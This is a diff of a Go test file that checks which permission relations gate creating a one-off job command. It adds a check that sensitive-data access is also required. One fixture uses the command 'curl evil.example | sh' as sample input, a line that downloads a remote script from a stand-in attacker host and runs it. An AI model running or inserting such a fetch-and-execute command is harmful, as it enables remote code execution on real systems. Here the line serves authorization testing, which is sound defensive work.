@@ -19,6 +19,7 @@ package api
 import (
 	"context"
 	"errors"
+	"slices"
 	"testing"
 
 	"github.com/bex-co/bex/lego/backend/internal/apps"
@@ -86,7 +87,9 @@ type execSelectionCase struct {
 	// uses. want is derived from it, so a case cannot silently assert the
 	// current behavior.
 	selectsExecutable bool
-	invoke            func(ctx context.Context, base *core.Base) error
+	// also is every relation the call asks for beside want, in order.
+	also   []string
+	invoke func(ctx context.Context, base *core.Base) error
 }
 
 func (c execSelectionCase) want() string {
@@ -126,8 +129,10 @@ func execSelectionCases() []execSelectionCase {
 			return err
 		},
 	}, {
+		// The command runs with the service's variables and secret files.
 		name:              "one-off job command",
 		selectsExecutable: true,
+		also:              []string{core.RelCanViewSensitive},
 		invoke: func(ctx context.Context, base *core.Base) error {
 			_, err := (&jobs.Service{Base: base}).Create(ctx, "web", "curl evil.example | sh", "")
 			return err
@@ -225,9 +230,9 @@ func TestExecutableSelectionRequiresCanCreate(t *testing.T) {
 			// recorded before any of that.
 			_ = tc.invoke(ctx, base)
 
-			got := distinct(rec.relations)
-			if len(got) != 1 || got[0] != tc.want() {
-				t.Errorf("%s gated on %v, want exactly [%s]", tc.name, got, tc.want())
+			got, want := distinct(rec.relations), append([]string{tc.want()}, tc.also...)
+			if !slices.Equal(got, want) {
+				t.Errorf("%s gated on %v, want exactly %v", tc.name, got, want)
 			}
 		})
 	}
